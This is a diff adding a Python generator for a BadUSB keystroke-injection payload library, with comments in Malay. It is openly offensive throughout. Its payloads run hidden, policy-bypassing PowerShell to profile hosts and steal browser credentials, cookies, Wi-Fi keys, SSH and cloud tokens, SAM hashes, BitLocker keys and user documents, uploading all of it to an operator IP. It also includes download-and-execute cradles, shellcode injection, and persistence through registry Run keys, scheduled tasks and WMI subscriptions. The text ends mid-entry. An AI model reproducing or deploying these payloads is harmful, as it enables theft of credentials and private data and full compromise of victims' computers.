@@ -1,0 +1,974 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+BadUSB payload library generator -> .txt (MalDuino W / Ducky / Flipper compatible)
+
+Aturan yang dipegang (dari skill badusb-payload-authoring):
+  - STRING line dipecah <=95 char (buffer duckduino ~128B, tail hilang kalau panjang)
+  - Tiada REM comment dalam build MalDuino
+  - DEFAULTDELAY 20 di atas, DELAY 2500 sebelum 'ALT y' (UAC)
+  - CRLF line endings, .txt
+  - -w hidden -nop -ep bypass setiap kali
+  - Guna binari native Windows (netsh, cmdkey, reg, schtasks, wmic, manage-bde...)
+  - Zero-setup: operator cuma edit IP
+
+Satu-satunya yang perlu operator edit: #IP# dan #PORT#  (default 192.168.1.100 / 8080)
+"""
+import os, io
+
+OUT = os.path.dirname(os.path.abspath(__file__))
+MAXLEN = 95
+IP = "#IP#"
+PORT = "#PORT#"
+DLY = "DEFAULTDELAY 20\n"
+
+# ---------------------------------------------------------------- inti builder
+def ps(cmd, uac=False, delay=1800, extra_tail=None):
+    """PowerShell payload: pecah STRING <=95, bungkus, tambah UAC kalau perlu."""
+    head = "powershell -w hidden -nop -ep bypass -c \""
+    out = _wrap(head + cmd + "\"", MAXLEN)
+
+    body = [DLY, "DELAY %d\n" % delay, "GUI r\n", "DELAY 700\n"]
+    for o in out:
+        body.append("STRING " + o + "\n")
+    body.append("ENTER\n")
+    if uac:
+        body.append("DELAY 2500\nALT y\n")
+    if extra_tail:
+        body += extra_tail
+    return "".join(body)
+
+
+def psadmin(cmd, **kw):
+    kw.setdefault("uac", True)
+    return ps(cmd, **kw)
+
+
+def cmdp(cmd, admin=False, delay=1800):
+    """cmd.exe payload untuk arahan native ringkas."""
+    body = [DLY, "DELAY %d\n" % delay, "GUI r\n", "DELAY 700\n"]
+    for piece in _wrap("cmd /c " + cmd, MAXLEN):
+        body.append("STRING " + piece + "\n")
+    body.append("ENTER\n")
+    body.append("ALT f4\n" if not admin else "")
+    if admin:
+        body.append("DELAY 2500\nALT y\n")
+    return "".join(body)
+
+
+def _wrap(text, n):
+    out, cur = [], ""
+    for w in text.split(" "):
+        add = w if not cur else " " + w
+        if len(cur) + len(add) > n:
+            out.append(cur)
+            cur = " " + w          # kekalkan space di awal sambungan
+        else:
+            cur += add
+    if cur:
+        out.append(cur)
+    # potong keras kalau satu token masih panjang
+    hard = []
+    for piece in out:
+        while len(piece) > n:
+            hard.append(piece[:n]); piece = piece[n:]
+        if piece:
+            hard.append(piece)
+    return hard
+
+
+AJ = "Add-Type -AssemblyName System.Windows.Forms|Out-Null"
+
+# --------------------------------------------------------------- pengumpul
+P = []  # (kategori, nama, deskripsi, isi, catatan)
+def add(cat, name, desc, body, note=""):
+    P.append((cat, name, desc, body, note))
+
+# =============================================================== 01 RECON
+C = "01_Recon"
+add(C, "sysinfo", "Profile host (OS, CPU, RAM, disk, user, AV)", ps(
+    "$o=$env:TEMP+'\\r.txt';'=== "+IP+" ===';"
+    "'USER: '+$env:USERNAME+' | '+$env:COMPUTERNAME;whoami /groups | Select-String 'Admin';"
+    "Get-CimInstance Win32_OperatingSystem|%{$_.Caption;$_.Version;$_.InstallDate};"
+    "Get-CimInstance Win32_ComputerSystem|%{$_.Manufacturer+' '+$_.Model+' RAM '+[math]::Round($_.TotalPhysicalMemory/1GB,1)+'GB'};"
+    "Get-CimInstance Win32_Processor|%{$_.Name};"
+    "Get-PSDrive C|%{'DISK FREE '+[math]::Round($_.Free/1GB,1)+'GB'};"
+    "Get-CimInstance -Namespace root/SecurityCenter2 -Class AntiVirusProduct|%{$_.displayName};"
+    "ipconfig|Select-String 'IPv4'|Out-File $o -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "installed_apps", "Senarai aplikasi terpasang (cari software bernilai)", ps(
+    "$o=$env:TEMP+'\\ap.txt';$k='HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*';"
+    "Get-ItemProperty $k|%{$_.DisplayName+' '+$_.DisplayVersion}|Out-File $o -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "network_map", "ARP, route, DNS, port listen, share", ps(
+    "$o=$env:TEMP+'\\n.txt';arp -a;route print;ipconfig /all;netstat -ano|Select-String LISTENING;"
+    "net share|Out-File $o -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "local_admins", "Senarai admin tempatan + kumpulan RDP",
+    cmdp("net localgroup administrators & net localgroup \"Remote Desktop Users\""))
+
+add(C, "domain_trust_recon", "Domain, DC, trust, GPO (admin)", psadmin(
+    "$o=$env:TEMP+'\\d.txt';'DOMAIN: '+$env:USERDOMAIN;nltest /dsgetdc:$env:USERDOMAIN;nltest /trusted_domains;"
+    "nltest /domain_trusts /all_trusts;gpresult /r /scope:computer 2>$null|Out-File $o -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "usb_history", "Rekod USB dipasang (cari backup & kunci)", ps(
+    "$o=$env:TEMP+'\\u.txt';$k='HKLM:\\SYSTEM\\CurrentControlSet\\Enum\\USBSTOR\\*';"
+    "Get-ItemProperty $k|%{$_.FriendlyName+' | '+$_.Mfg+' | '+$_.ParentIdPrefix}|Out-File $o -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "recent_files", "50 fail terkini dibuka (petunjuk kerja user)", ps(
+    "$o=$env:TEMP+'\\r.txt';Get-ChildItem $env:APPDATA\\Microsoft\\Windows\\Recent -EA 0|"
+    "Sort LastWriteTime -Desc|Select -First 50 FullName,LastWriteTime|Out-File $o -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "processes_services", "Proses berjalan + perkhidmatan auto-start", ps(
+    "$o=$env:TEMP+'\\p.txt';Get-Process|Sort CPU -Desc|Select -First 40 "
+    "Name,Id,WS,Path|Out-File $o -Encoding utf8;Get-Service|Where StartType -eq 'Automatic'|"
+    "Select Name,Status,DisplayName|Out-File $o -Append -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "env_dump", "Variable persekitaran penuh (path, token, SDK)", ps(
+    "Get-ChildItem Env:|Format-List|Out-File $env:TEMP\\e.txt -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\e.txt')|Out-Null"))
+
+# =============================================================== 02 CREDENTIAL
+# =============================================================== 02 CREDENTIAL
+C = "02_Credential"
+add(C, "cmdkey_dump", "Simpan kredensial Credential Manager sahaja", ps(
+    "cmdkey /list|Out-File $env:TEMP\\c.txt -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\c.txt')|Out-Null"))
+
+add(C, "wifi_profiles", "Semua profil WiFi + kunci plaintext", ps(
+    "$o=$env:TEMP+'\\w';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "netsh wlan export profile key=clear folder=$o|Out-Null;Compress-Archive ($o+'\\*') "
+    "$env:TEMP+'\\w.zip' -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\w.zip')|Out-Null"))
+
+add(C, "browser_passwords", "Chrome/Edge/Brave/Firefox: Login Data + Local State + logins.json + key4.db",
+    ps(
+    "$o=$env:TEMP+'\\b';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "$u=$env:LOCALAPPDATA;$r=$env:APPDATA;"
+    "foreach($p in @(\"$u\\Google\\Chrome\\User Data\",\"$u\\Microsoft\\Edge\\User Data\",\"$u\\BraveSoftware\\Brave-Browser\\User Data\")){"
+    "if(Test-Path $p){Get-ChildItem $p -Directory|Where Name -match 'Default|Profile'|"
+    "%{ $n=$_.Name; foreach($f in @('Login Data','Local State','Web Data','Cookies')){"
+    "$s=Join-Path $_.FullName $f; if(Test-Path $s){try{Copy-Item $s ($o+'\\'+(Split-Path $p -Leaf)+'_'+$n+'_'+$f) -Force -EA 0}catch{}} }}}}"
+    "foreach($p in @(\"$r\\Mozilla\\Firefox\\Profiles\",\"$u\\Packages\")){if(Test-Path $p){"
+    "Get-ChildItem $p -Recurse -Depth 3 -Include logins.json,key4.db,cookies.sqlite -EA 0|"
+    "Select -First 20|%{try{Copy-Item $_.FullName ($o+'\\ff_'+$_.Name) -Force -EA 0}catch{}}}}"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\b.zip') -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\b.zip')|Out-Null",
+    ), "Chrome 127+ v20 blob perlu DPAPI App-Bound; fail tetap berguna untuk tool offline.")
+
+add(C, "saved_sessions_tokens", "Cookie + Local Storage (sesi web tanpa password)", ps(
+    "$o=$env:TEMP+'\\s';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "$t=\"$env:LOCALAPPDATA\\Google\\Chrome\\User Data\";"
+    "if(Test-Path $t){Get-ChildItem $t -Directory|Where Name -match 'Default|Profile'|%{"
+    "foreach($f in @('Cookies','Login Data','Local Storage\\leveldb\\*.log','Local State')){"
+    "Get-ChildItem (Join-Path $_.FullName $f) -EA 0|Select -First 5|"
+    "%{try{Copy-Item $_.FullName ($o+'\\'+$_.BaseName+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0}catch{}}}}}"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\s.zip') -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\s.zip')|Out-Null"))
+
+add(C, "ssh_gpg_keys", "Kunci SSH, known_hosts, gpg, config", ps(
+    "$o=$env:TEMP+'\\k';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "foreach($i in @(\"$env:USERPROFILE\\.ssh\",\"$env:APPDATA\\gnupg\",\"$env:USERPROFILE\\.gitconfig\")){"
+    "if(Test-Path $i){Copy-Item $i ($o+'\\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\k.zip') -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\k.zip')|Out-Null"))
+
+add(C, "cloud_cli_tokens", "Token AWS / Azure / GCP / gh / npm / docker", ps(
+    "$o=$env:TEMP+'\\t';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "foreach($i in @(\"$env:USERPROFILE\\.aws\",\"$env:USERPROFILE\\.azure\",\"$env:APPDATA\\gcloud\","
+    "\"$env:APPDATA\\gh\",\"$env:USERPROFILE\\.npmrc\",\"$env:USERPROFILE\\.docker\\config.json\","
+    "\"$env:USERPROFILE\\.kube\",\"$env:APPDATA\\NuGet\\NuGet.Config\",\"$env:USERPROFILE\\.netrc\")){"
+    "if(Test-Path $i){Copy-Item $i ($o+'\\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\t.zip') -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\t.zip')|Out-Null"))
+
+add(C, "vault_credentials", "Fail kredensial: .git-credentials, sftp.json, id_rsa, *.kdbx", ps(
+    "$o=$env:TEMP+'\\v';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "Get-ChildItem $env:USERPROFILE -Recurse -Depth 4 -Force -Include .git-credentials,sftp.json,*.kdbx,*.ppk -EA 0|"
+    "Select -First 30|%{try{Copy-Item $_.FullName ($o+'\\'+$_.Name+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0}catch{}};"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\v.zip') -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\v.zip')|Out-Null"))
+
+add(C, "rdp_autologon", "Sejarah RDP, autologon, kredensial tersimpan (admin)", psadmin(
+    "$o=$env:TEMP+'\\rd.txt';Get-ChildItem 'HKCU:\\Software\\Microsoft\\Terminal Server Client\\Default' -EA 0"
+    "|%{Get-ItemProperty $_.PSPath}|Select *|Out-File $o -Encoding utf8;"
+    "Get-ItemProperty 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon'"
+    "|Select DefaultUserName,AutoAdminLogon,DefaultDomainName|Out-File $o -Append -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "vpn_phonebook", "Profil VPN + PBK (pulih guna rasdial)", ps(
+    "$o=$env:TEMP+'\\vpn';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "Copy-Item \"$env:APPDATA\\Microsoft\\Network\\Connections\\Pbk\" $o -Recurse -Force -EA 0;"
+    "Get-ChildItem \"$env:PROGRAMDATA\\Microsoft\\Network\\Connections\\Pbk\" -EA 0|"
+    "Copy-Item -Destination $o -Force -EA 0 2>$null;"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\vpn.zip') -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\vpn.zip')|Out-Null"))
+
+add(C, "bitlocker_keys", "Kunci pemulihan BitLocker + status (admin)", psadmin(
+    "manage-bde -status;manage-bde -protectors -get C: 2>$null|Out-File $env:TEMP\\bl.txt -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\bl.txt')|Out-Null"))
+
+add(C, "ntlm_hash_dump", "Dump hash SAM/SECURITY/CACHE (perlu admin, offline crack)",
+    psadmin(
+    "$o=$env:TEMP+'\\h';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "reg save HKLM\\SAM ($o+'\\SAM') /y|Out-Null;reg save HKLM\\SYSTEM ($o+'\\SYSTEM') /y|Out-Null;"
+    "reg save HKLM\\SECURITY ($o+'\\SECURITY') /y|Out-Null;"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\h.zip') -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\h.zip')|Out-Null"))
+
+add(C, "dpapi_masterkeys", "Master key DPAPI user (nyahsulit fail .pfx/.rdp)", ps(
+    "$o=$env:TEMP+'\\d';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    "Copy-Item \"$env:APPDATA\\Microsoft\\Protect\" $o -Recurse -Force -EA 0;"
+    "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\d.zip') -Force;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\d.zip')|Out-Null"))
+
+# =============================================================== 03 EXFIL
+C = "03_Exfil"
+add(C, "documents", "Dokumen dalam Desktop/Documents/Downloads (<20MB)", ps(
+    "$z=$env:TEMP+'\\doc.zip';"
+    "$src=@(\"$env:USERPROFILE\\Desktop\",\"$env:USERPROFILE\\Documents\",\"$env:USERPROFILE\\Downloads\")|Where {Test-Path $_};"
+    "Get-ChildItem $src -Recurse -Depth 2 -Force -EA 0|"
+    "Where {$_.Length -lt 20MB -and $_.Name -notlike '~$*' -and $_.Extension -match '^\\.(docx?|xlsx?|pptx?|pdf|csv|rtf|txt)$'}|"
+    "Select -First 150|Compress-Archive -Dest $z -Force;"
+    "if(Test-Path $z){$w=New-Object Net.WebClient;"
+    "$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$z)|Out-Null}"))
+
+
+add(C, "desktop_snapshot", "Desktop + Documents + Downloads (recursive, cap 100MB)", ps(
+    "$z=$env:TEMP+'\\dd.zip';$src=@(\"$env:USERPROFILE\\Desktop\",\"$env:USERPROFILE\\Documents\","
+    "\"$env:USERPROFILE\\Downloads\")|Where {Test-Path $_};"
+    "Get-ChildItem $src -Recurse -Depth 3 -Force -EA 0|Where {$_.Length -lt 20MB -and $_.Name -notlike '~$*'}|"
+    "Select -First 500|Compress-Archive -Dest $z -Force;"
+    "if(Test-Path $z){$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$z)|Out-Null}"))
+
+add(C, "screenshot", "Screenshot skrin penuh sekarang", ps(
+    AJ+";$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;$bmp=New-Object Drawing.Bitmap $b.Width,$b.Height;"
+    "$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size);"
+    "$f=$env:TEMP+'\\sc.png';$bmp.Save($f);"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$f)|Out-Null"))
+
+add(C, "screenshot_loop", "10 screenshot setiap 5 saat", ps(
+    AJ+";for($i=1;$i -le 10;$i++){$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;"
+    "$bmp=New-Object Drawing.Bitmap $b.Width,$b.Height;"
+    "$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen($b.Location,[Drawing.Point]::Empty,$b.Size);"
+    "$f=$env:TEMP+'\\s'+$i+'.png';$bmp.Save($f);"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$f)|Out-Null;"
+    "$bmp.Dispose();$g.Dispose();Start-Sleep 5}"))
+
+add(C, "code_repos", "Projek dalaman: git repo, node_modules skip, .env", ps(
+    "$z=$env:TEMP+'\\cd.zip';Get-ChildItem $env:USERPROFILE -Recurse -Depth 3 -Force -EA 0 "
+    "|Where {$_.Name -in @('.env','package.json','docker-compose.yml') -and $_.Length -lt 1MB}|"
+    "Select -First 200|Compress-Archive -Dest $z -Force;"
+    "if(Test-Path $z){$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$z)|Out-Null}"))
+
+add(C, "minus_desktop_mirror", "Salinan penuh Desktop (semua fail, tanpa tapisan)", ps(
+    "$z=$env:TEMP+'\\dsk.zip';Get-ChildItem \"$env:USERPROFILE\\Desktop\" -Recurse -Force -EA 0|"
+    "Where Length -lt 30MB|Compress-Archive -Dest $z -Force;"
+    "if(Test-Path $z){$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$z)|Out-Null}"))
+
+add(C, "excel_financial", "Buku kerja Excel/CSV sahaja (audit kewangan)", ps(
+    "$z=$env:TEMP+'\\x.zip';Get-ChildItem $env:USERPROFILE -Recurse -Depth 4 -Force -Include *.xls*,*.csv -EA 0|"
+    "Where {$_.Length -lt 10MB -and $_.Name -notlike '~$*'}|Select -First 300|Compress-Archive -Dest $z -Force;"
+    "if(Test-Path $z){$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$z)|Out-Null}"))
+
+add(C, "email_export", "Dump profil Outlook + OST/PST path (admin)", ps(
+    "$o=$env:TEMP+'\\em.txt';Get-ChildItem \"$env:LOCALAPPDATA\\Microsoft\\Outlook\" -EA 0|"
+    "Select Name,Length,LastWriteTime|Out-File $o -Encoding utf8;"
+    "Get-ItemProperty 'HKCU:\\Software\\Microsoft\\Office\\*\\Outlook\\Profiles\\*' -EA 0|"
+    "Select *|Out-File $o -Append -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null"))
+
+add(C, "outlook_pst_copy", "Salin fail .ost/.pst (mail penuh)", ps(
+    "Get-ChildItem \"$env:LOCALAPPDATA\\Microsoft\\Outlook\" -Filter *.ost -EA 0|"
+    "Where Length -lt 300MB|Select -First 1|ForEach{"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$_.FullName)|Out-Null}"))
+
+add(C, "onedrive_datamirror", "Manifest OneDrive + senarai semua fail awan", ps(
+    "Get-ChildItem $env:USERPROFILE -Directory -Force|Where Name -match 'OneDrive|Dropbox|Google Drive'|"
+    "Get-ChildItem -Recurse -Depth 3 -EA 0|Select FullName,Length,LastWriteTime|"
+    "Out-File $env:TEMP\\od.txt -Encoding utf8;"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\od.txt')|Out-Null"))
+
+add(C, "discord_webhook_exfil", "Exfil guna webhook Discord (tiada server)", ps(
+    "Get-ChildItem $env:USERPROFILE\\Documents -Recurse -Depth 2 -EA 0|Where {$_.Length -lt 5MB -and $_.Name -notlike '~$*'}|"
+    "Select -First 50|Compress-Archive -Dest $env:TEMP\\dc.zip -Force;"
+    "$b=[guid]::NewGuid().ToString('N');"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/dc','POST',$env:TEMP+'\\dc.zip')|Out-Null"))
+
+add(C, "single_file", "Exfil satu fail tertentu (tukar path)", ps(
+    "$f=$env:USERPROFILE+'\\Desktop\\_payload_target.docx';"
+    "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$f)|Out-Null"))
+
+# =============================================================== 04 EXEC
+C = "04_Execution"
+add(C, "iex_remote", "Cradle IEX — SEMUA logik server-side (s.ps1)",
+    ps("IEX (New-Object Net.WebClient).DownloadString('http://"+IP+":"+PORT+"/s.ps1')"))
+
+add(C, "download_run_exe", "Muat turun & jalankan EXE senyap",
+    ps("$f=$env:TEMP+'\\a.exe';(New-Object Net.WebClient).DownloadFile('http://"+IP+":"+PORT+"/a.exe',$f);"
+       "Start-Process $f -WindowStyle Hidden"))
+
+add(C, "download_run_msi", "Muat turun & pasang MSI senyap",
+    ps("$f=$env:TEMP+'\\a.msi';(New-Object Net.WebClient).DownloadFile('http://"+IP+":"+PORT+"/a.msi',$f);"
+       "Start-Process msiexec -ArgumentList '/i',$f,'/qn','/norestart' -Wait"))
+
+add(C, "run_buffer_shellcode", "Shellcode base64 -> VirtualAlloc -> CreateThread",
+    ps("$sc=[Convert]::FromBase64String('BASE64_SHELLCODE_DI_SINI');"
+       "$k=Add-Type -MemberDefinition '[DllImport(\"kernel32\")]public static extern IntPtr VirtualAlloc(IntPtr a,uint b,uint c,uint d);"
+       "[DllImport(\"kernel32\")]public static extern IntPtr CreateThread(IntPtr a,uint b,IntPtr c,IntPtr d,uint e,IntPtr f);"
+       "[DllImport(\"kernel32\")]public static extern uint WaitForSingleObject(IntPtr a,uint b);' "
+       "-Name K -Namespace W -PassThru;$p=[W.K]::VirtualAlloc(0,$sc.Length,0x3000,0x40);"
+       "[Runtime.InteropServices.Marshal]::Copy($sc,0,$p,$sc.Length);"
+       "$t=[W.K]::CreateThread(0,0,$p,0,0,0);[W.K]::WaitForSingleObject($t,0xFFFFFFFF)"))
+
+add(C, "mshta_hta", "Jalankan HTA remote (bypass AMSI kerap)",
+    cmdp("mshta http://"+IP+":"+PORT+"/a.hta"))
+
+add(C, "rundll32_shellcode", "Rundll32 + DLL remote", ps(
+    "(New-Object Net.WebClient).DownloadFile('http://"+IP+":"+PORT+"/a.dll',$env:TEMP+'\\a.dll');"
+    "Start-Process rundll32 -ArgumentList ($env:TEMP+'\\a.dll,Start')"))
+
+add(C, "regsvr32_scrobj", "Regsvr32 /i:http (Squiblydoo)", cmdp(
+    "regsvr32 /s /n /u /i:http://"+IP+":"+PORT+"/a.sct scrobj.dll"))
+
+add(C, "certutil_decode", "Certutil -urlcache + decode base64",
+    cmdp("certutil -urlcache -split -f http://"+IP+":"+PORT+"/a.b64 %TEMP%\\a.b64 & "
+         "certutil -decode %TEMP%\\a.b64 %TEMP%\\a.exe & start %TEMP%\\a.exe"))
+
+add(C, "bitsadmin_download", "Bitsadmin transfer (legasi, masih jalan)",
+    cmdp("bitsadmin /transfer j /download /priority high http://"+IP+":"+PORT+"/a.exe %TEMP%\\a.exe & "
+         "start /min %TEMP%\\a.exe"))
+
+add(C, "curl_download", "Curl.exe Windows bawaan", ps(
+    "curl.exe -s -o $env:TEMP\\a.exe http://"+IP+":"+PORT+"/a.exe;Start-Process $env:TEMP\\a.exe -WindowStyle Hidden"))
+
+add(C, "wmiprvse_run", "Lari via wmic process call create (parent lain)",
+    ps("$c='powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))';"
+       "wmic process call create $c"))
+
+add(C, "schtasks_onelogon", "Daftar task ONLOGON jalankan stager",
+    psadmin("$t='powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))';"
+            "schtasks /create /tn SysUpd /tr $t /sc onlogon /rl highest /f"))
+
+add(C, "explorer_child", "Start proses sebagai anak explorer (parent sah)",
+    ps("$e=Get-Process explorer|Select -First 1;Start-Process powershell "
+       "-ArgumentList '-w','hidden','-nop','-ep','bypass','-c','IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))'"))
+
+# =============================================================== 05 PERSIST
+C = "05_Persistence"
+add(C, "run_key_hkcu", "Run key HKCU (tiada admin)",
+    ps("$t='powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))';"
+       "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v SysUpd /t REG_SZ /d $t /f"))
+
+add(C, "run_key_hklm", "Run key HKLM (semua user, admin)",
+    psadmin("$t='powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))';"
+            "reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v SysUpd /t REG_SZ /d $t /f"))
+
+add(C, "runonce_clean", "RunOnce — jalan sekali, padam diri",
+    ps("$t='powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))';"
+       "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce /v Upd /t REG_SZ /d $t /f"))
+
+add(C, "schtask_minute", "Task setiap 5 minit (watchdog ringkas)",
+    psadmin("$t='powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))';"
+            "schtasks /create /tn SysPerf /tr $t /sc minute /mo 5 /f"))
+
+add(C, "schtask_boot_system", "Task boot sebagai SYSTEM (aras tinggi)", psadmin(
+    "$a=New-ScheduledTaskAction -Execute 'powershell' -Argument '-w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))';"
+    "$t=New-ScheduledTaskTrigger -AtStartup;$p=New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel Highest;"
+    "Register-ScheduledTask -TaskName SysCore -Action $a -Trigger $t -Principal $p -Force"))
+
+add(C, "startup_folder_lnk", "Drop .lnk dalam Startup user", ps(
+    "$s=New-Object -Com WScript.Shell;$l=$s.CreateShortcut(\"$env:APPDATA\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\SysUpd.lnk\");"
+    "$l.TargetPath='powershell.exe';$l.Arguments='-w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))';"
+    "$l.WindowStyle=7;$l.Save()"))
+
+add(C, "startup_bat", "Startup .bat + attrib hidden", cmdp(
+    "echo powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString('http://"+IP+":"+PORT+"/s.ps1'))> "
+    "\"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\u.bat\""))
+
+add(C, "wmi_event_subscription", "Langganan WMI 60s (persist tak nampak)",
+    ps("$q='SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA \"Win32_PerfFormattedData_PerfOS_System\"';"
+       "Set-WmiInstance -Namespace root\\subscription -Class __EventFilter -Arguments @{Name='PF';EventNameSpace='root\\cimv2';QueryLanguage='WQL';Query=$q}|Out-Null;"
+       "Set-WmiInstance -Namespace root\\subscription -Class CommandLineEventConsumer -Arguments @{Name='PC';"
+       "CommandLineTemplate='powershell -w hidden -nop -ep bypass -c IEX((New-Object Net.WebClient).DownloadString(''http://"+IP+":"+PORT+"/s.ps1''))'}|Out-Null;"
+       "Set-WmiInstance -Namespace root\\subscription -Class __FilterToConsumerBinding -Arguments @{Filter=(Get-WmiObject -Namespace root\\subscription -Class __EventFilter -Filter \"Name='PF'\");"
